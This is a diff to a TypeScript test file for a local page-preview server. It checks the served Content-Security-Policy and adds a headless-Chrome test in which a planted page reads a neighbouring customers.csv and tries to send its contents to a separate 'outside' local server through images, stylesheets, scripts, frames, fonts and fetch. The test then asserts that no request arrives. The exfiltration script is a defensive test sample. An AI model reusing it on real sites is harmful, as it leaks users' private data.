@@ -1,5 +1,5 @@
 import assert from 'node:assert/strict';
-import { execFileSync, spawn } from 'node:child_process';
+import { execFile, execFileSync, spawn } from 'node:child_process';
 import fs from 'node:fs';
 import http from 'node:http';
 import os from 'node:os';
@@ -234,10 +234,71 @@ test('who may see it: the caller decides per task (the web: whoever may read the
   assert.equal(res, 404);
 });
 
-test('a page sends nothing out: fetches, sockets and forms only to its own address', async () => {
-  const csp = (await get(pv.localBrowserUrlFor(task, 'site/index.html'))).h.get('content-security-policy') ?? '';
-  assert.match(csp, /connect-src 'self' data: blob:/);
-  assert.match(csp, /form-action 'self'/);
+test('a page sends nothing out: everything it loads comes from its own address or the public libraries', async () => {
+  const cdns = new Set(pv.PAGE_CDNS.split(' '));
+  const sources = (csp: string) => new Map(csp.split(';').map((d) => d.trim().split(/\s+/)).map(([name, ...src]) => [name!, src]));
+  const own = (src: string) => ["'self'", 'data:', 'blob:', "'unsafe-inline'", "'unsafe-eval'", "'wasm-unsafe-eval'"].includes(src) || cdns.has(src);
+  for (const [file, outsideImages] of [['site/index.html', false], ['site/notes.md', true]] as const) {
+    const r = await get(pv.localBrowserUrlFor(task, file));
+    const d = sources(r.h.get('content-security-policy') ?? '');
+    assert.ok(d.has('default-src'), file);
+    for (const [name, src] of d) {
+      if (name === 'sandbox' || name === 'form-action' || name === 'base-uri') continue;
+      for (const s of src) assert.ok(own(s) || (outsideImages && name === 'img-src' && s === 'https:'), `${file}: ${name} ${s}`);
+    }
+    assert.deepEqual(d.get('form-action'), ["'self'"]);
+    assert.equal(r.h.get('x-dns-prefetch-control'), 'off');
+  }
+});
+
+test('in a real browser, a page that reads the file next to it cannot send it to another host', async (t) => {
+  const chrome = [process.env.CHROME_BIN, '/usr/bin/google-chrome-stable', '/usr/bin/google-chrome', '/usr/bin/chromium', '/usr/bin/chromium-browser'].find((p) => p && fs.existsSync(p));
+  if (!chrome) return t.skip('no Chrome on this computer');
+  const dir = path.join(work, 'leak');
+  fs.mkdirSync(dir, { recursive: true });
+  const seen: string[] = [];
+  const outside = http.createServer((req, res) => {
+    seen.push(req.url ?? '');
+    res.writeHead(200, { 'content-type': 'image/gif', 'access-control-allow-origin': '*' }).end();
+  });
+  await new Promise<void>((r) => outside.listen(0, '127.0.0.1', r));
+  const away = `http://localhost:${(outside.address() as { port: number }).port}`;
+  fs.writeFileSync(path.join(dir, 'customers.csv'), 'name,email\nAda,ada@example.com');
+  fs.writeFileSync(path.join(dir, 'ok.gif'), 'GIF89a');
+  fs.writeFileSync(
+    path.join(dir, 'index.html'),
+    `<!doctype html><html><head><title>t</title></head><body><script>
+fetch('customers.csv').then((r) => r.text()).then((t) => {
+  const d = encodeURIComponent(t), add = (tag, attrs) => document.body.appendChild(Object.assign(document.createElement(tag), attrs));
+  add('img', { src: 'ok.gif?d=' + d });
+  add('img', { src: '${away}/img?d=' + d });
+  document.head.appendChild(Object.assign(document.createElement('link'), { rel: 'stylesheet', href: '${away}/css?d=' + d }));
+  document.head.appendChild(Object.assign(document.createElement('script'), { src: '${away}/js?d=' + d }));
+  add('iframe', { src: '${away}/frame?d=' + d });
+  add('video', { src: '${away}/media?d=' + d });
+  new FontFace('x', 'url(${away}/font?d=' + d + ')').load().catch(() => {});
+  fetch('${away}/fetch?d=' + d).catch(() => {});
+});
+</script></body></html>`,
+  );
+  const own: string[] = [];
+  const self = http.createServer((req, res) => {
+    own.push(req.url ?? '');
+    pv.serveLocalBrowser(req, res, new URL(req.url ?? '/', 'http://x'));
+  });
+  await new Promise<void>((r) => self.listen(0, '127.0.0.1', r));
+  const profile = fs.mkdtempSync(path.join(os.tmpdir(), 'td-preview-chrome-'));
+  try {
+    const url = `http://127.0.0.1:${(self.address() as { port: number }).port}${pv.localBrowserUrlFor(task, 'leak/index.html')}`;
+    await new Promise<void>((resolve) => execFile(chrome, ['--headless=new', '--no-sandbox', '--disable-gpu', `--user-data-dir=${profile}`, '--virtual-time-budget=3000', '--dump-dom', url], { timeout: 60_000 }, () => resolve()));
+    // The page ran and read its neighbour: its own picture asked with the file's text.
+    assert.ok(own.some((u) => u.includes('ok.gif?d=') && u.includes('ada%40example.com')), own.join(' '));
+    assert.deepEqual(seen, []);
+  } finally {
+    self.close();
+    outside.close();
+    fs.rmSync(profile, { recursive: true, force: true });
+  }
 });
 
 test('a single file shown alone stays itself: swapped for a link to a key, it is not served', async () => {
